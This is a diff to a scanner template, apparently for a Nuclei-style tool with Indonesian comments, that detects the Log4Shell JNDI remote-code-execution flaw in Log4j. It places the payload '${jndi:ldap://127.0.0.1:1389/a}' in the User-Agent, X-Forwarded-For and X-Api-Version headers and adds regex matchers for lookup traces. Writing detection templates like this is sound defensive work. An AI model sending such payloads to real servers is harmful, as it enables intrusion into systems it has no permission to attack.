@@ -1,6 +1,6 @@
 ﻿id: log4j-jndi-rce
 name: Log4Shell (CVE-2021-44228) - Log4j JNDI RCE
-severity: CRITICAL
+severity: HIGH
 owasp: A06
 tags: [log4j, rce, jndi, cve-2021-44228]
 description: Server rentan terhadap Log4Shell RCE via JNDI lookup di input yang di-log.
@@ -9,10 +9,19 @@ request:
   method: GET
   path: /
   headers:
-    User-Agent: ""
-    X-Forwarded-For: ""
-    X-Api-Version: ""
+    User-Agent: "${jndi:ldap://127.0.0.1:1389/a}"
+    X-Forwarded-For: "${jndi:ldap://127.0.0.1:1389/a}"
+    X-Api-Version: "${jndi:ldap://127.0.0.1:1389/a}"
 
+# CATATAN: tanpa OOB callback, Log4Shell tidak bisa dipastikan 100%.
+# Template ini hanya match jika ada jejak lookup JNDI di response.
+# Severity diturunkan ke HIGH sampai dikonfirmasi OOB.
 matchers:
+  - type: regex
+    regex:
+      - "jndi:ldap"
+      - "JNDI"
+      - "javax.naming"
+    condition: or
   - type: status
     status: [200, 301, 302, 400, 401, 403, 404, 500]
